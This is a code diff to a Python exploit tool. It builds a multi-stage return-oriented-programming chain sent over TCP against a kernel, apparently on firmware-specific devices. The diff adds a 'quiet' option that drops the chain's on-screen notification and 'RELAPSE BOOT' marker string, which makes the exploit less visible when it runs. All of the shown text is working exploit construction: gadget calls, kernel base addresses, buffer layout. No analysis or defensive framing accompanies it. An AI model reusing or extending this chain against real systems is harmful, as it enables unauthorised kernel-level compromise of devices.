@@ -97,7 +97,7 @@ def _patch_post_esc(bin_data):
 class RelapseOrchestrator(RelapseStageMixin):
     """Drives the multi-stage relapse exploit over TCP."""
 
-    def __init__(self, conn, N, LC, LK_base, kernel_base, fw, ko):
+    def __init__(self, conn, N, LC, LK_base, kernel_base, fw, ko, quiet=False):
         self.conn = conn
         self.N = N
         self.LC = LC
@@ -105,6 +105,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         self.kbase = kernel_base
         self.fw = fw
         self.ko = ko
+        self.quiet = quiet
 
         ro = RELAPSE_OFFSETS.get(fw)
         if ro is None:
@@ -925,7 +926,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         return False
 
 
-def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
+def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko, quiet=False):
     """Bootstrap chain: echo test + reload_loop into CHAIN_B."""
     buf_off = rop.N_BUF_RECV
     BUF = N + buf_off
@@ -941,9 +942,10 @@ def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
     # (Echo failed) before any later stage ran; later stages repair
     # via phase0 and work fine.
 
-    r.nop()
-    m0 = r.pos() + 8
-    r.pop_rdi(0); r.call_n(rop.N_SENDNOTIF)
+    if not quiet:
+        r.nop()
+        m0 = r.pos() + 8
+        r.pop_rdi(0); r.call_n(rop.N_SENDNOTIF)
 
     buf_slot = r.tcp_send(8)
 
@@ -952,9 +954,11 @@ def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
     echo = r.place(struct.pack('<II', 0xDEADBEEF, 0xCAFEF00D))
     r.place(b'\x00' * 1400)
     mp = r.place(b'\x00' * 8)
-    s0 = r.place(b'RELAPSE BOOT\x00')
+
+    if not quiet:
+        s0 = r.place(b'RELAPSE BOOT\x00')
+        r.set(m0, r.addr(s0))
 
     r.set(mp_slot, r.addr(mp))
-    r.set(m0, r.addr(s0))
     r.set(buf_slot, r.addr(echo))
     return r.build(auto_ending=False)
